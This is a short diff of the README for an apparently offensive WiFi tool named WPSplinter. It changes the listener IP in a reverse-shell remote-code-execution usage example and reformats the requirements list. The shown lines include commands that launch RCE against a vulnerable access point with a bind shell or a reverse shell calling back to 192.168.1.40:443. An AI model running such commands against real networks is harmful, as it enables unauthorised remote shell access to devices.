@@ -59,7 +59,7 @@ sudo python3 WPSplinter.py -i wlan0mon -s vulnerable --mode rce --bindport 1337
 Reverse shell:
 
 ```bash
-sudo python3 WPSplinter.py -i wlan0mon -s vulnerable --mode rce --lhost 192.168.1.36 --lport 443
+sudo python3 WPSplinter.py -i wlan0mon -s vulnerable --mode rce --lhost 192.168.1.40 --lport 443
 ```
 
 
@@ -73,7 +73,8 @@ sudo python3 WPSplinter.py -i wlan0mon -s vulnerable --mode rce --lhost 192.168.
 ## Requirements
 
 - Linux with a WiFi adapter supporting monitor mode and frame injection
-- Python 3 + [Scapy](https://scapy.net/) (`pip install scapy`)
+
+- Python 3 + Scapy
 
 
 <br>
